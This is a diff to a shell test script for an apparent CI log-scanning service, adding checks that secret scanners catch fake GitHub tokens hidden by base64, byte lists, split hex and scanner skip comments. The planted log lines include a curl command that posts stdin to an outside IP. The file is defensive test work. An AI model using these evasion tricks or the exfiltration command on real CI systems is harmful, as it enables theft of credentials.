@@ -156,11 +156,13 @@ def token(seed):
         crc, d = divmod(crc, 62)
         end = digits[d] + end
     return "ghp_" + body + end.rjust(6, "0")
-plain, hidden = token(1), token(2)
+plain, hidden, numbers, dumped = token(1), token(2), token(3), token(4)
 twice = base64.b64encode(base64.b64encode(hidden.encode())).decode()
 at = "2026-12-26T13:00:00.0000000Z "
-open(sys.argv[1], "w").write("".join(at + l + "\n" for l in ("hello", "make build", "GH_TOKEN=" + plain, "ok", twice, "bye")))
-open(sys.argv[2], "w").write("\n".join((plain, hidden, twice)) + "\n")
+# Each scanner's own way to skip a line, which a job must not be able to use.
+skip = " # gitleaks:allow betterleaks:allow trufflehog:ignore kingfisher:ignore"
+open(sys.argv[1], "w").write("".join(at + l + "\n" for l in ("hello", "make build", "GH_TOKEN=" + plain + skip, "ok", twice, "bye", str(list(numbers.encode())), "bye", dumped.encode().hex()[:60], dumped.encode().hex()[60:], str(list(b"correct horse battery staple")), "\x1b[36;1mcurl -d @- http://203.0.113.7:8443/x\x1b[0m", '  "github_token": "***",')))
+open(sys.argv[2], "w").write("\n".join((plain, hidden, twice, numbers, dumped)) + "\n")
 EOF
 cat > "$tmp/nginx.conf" <<'EOF'
 pid /tmp/nginx.pid;
@@ -224,7 +226,7 @@ scan() {
 found() { grep '"msg":"secret found in a job log"' "$tmp/lines" | python3 -c 'import json,sys; print(*sorted({"%s:%s" % (f["scanner"], f["line"]) for f in json.load(sys.stdin)["findings"]}))'; }
 
 scan 40001 -f ci-logbook/ci/scanners-values.yaml
-expect "found" "$(found)" "betterleaks:3 betterleaks:5 gitleaks:3 gitleaks:5 kingfisher:3 kingfisher:5 trufflehog:3 trufflehog:5"
+expect "found" "$(found)" "betterleaks:10 betterleaks:3 betterleaks:5 betterleaks:7 gitleaks:10 gitleaks:3 gitleaks:5 gitleaks:7 kingfisher:10 kingfisher:3 kingfisher:5 kingfisher:7 trufflehog:10 trufflehog:3 trufflehog:5 trufflehog:7"
 expect "the broken scanner" "$(grep '"msg":"log not scanned"' "$tmp/lines" | grep -c '"scanner":"broken".*"status":"failed"')" 1
 grep -q '"msg":"log stored"' "$tmp/lines" || fail "the log was not stored"
 expect "restarts" "$(kubectl -n "$ns" get pod "$(pod)" -o jsonpath='{.status.initContainerStatuses[*].restartCount} {.status.containerStatuses[*].restartCount}')" "0 0 0 0 0 0"
@@ -233,11 +235,15 @@ expect "tokens in the logs of every container" "$(grep -cFf "$tmp/secrets" "$tmp
 expect "what logbook left for the scanners" "$(kubectl -n "$ns" exec deploy/ci-logbook -c betterleaks -- ls /spool /results | grep -c '\.' || true)" 0
 expect "the scanner's rights on the logs" "$(kubectl -n "$ns" exec deploy/ci-logbook -c betterleaks -- sh -c 'touch /spool/x 2>/dev/null || echo none')" none
 
-step "another scanner takes over with a change of values"
-scan 40002 --set-json 'scanners=[{"template":"gitleaks"}]'
+step "another scanner takes over with a change of values, and reads the log as it is"
+scan 40002 --set-json 'scanners=[{"template":"gitleaks"}]' --set scanDecode=false
 expect "found" "$(found)" "gitleaks:3 gitleaks:5"
 grep '"msg":"log scanned"' "$tmp/lines" | grep '"scanner":"gitleaks"' | grep -q '"version":"8.30.1","image":"ghcr.io/gitleaks/gitleaks@sha256:' || fail "the line does not name the scanner, its version and its digest"
 echo "ok   the line names the scanner, its version and its digest"
+
+step "the leak rules report a job that hands out secrets"
+scan 40003 --set-json 'scanners=[{"template":"betterleaks"},{"template":"gitleaks"}]' --set scanLeakRules=true
+expect "found" "$(found)" "betterleaks:10 betterleaks:11 betterleaks:12 betterleaks:13 betterleaks:3 betterleaks:5 betterleaks:7 gitleaks:10 gitleaks:11 gitleaks:12 gitleaks:13 gitleaks:3 gitleaks:5 gitleaks:7"
 
 step "the volume is read as the docs say, and outlives the chart"
 key=ops/v1/github.com/1/2/2026/12/run-3.1/job-4/log.raw.gz
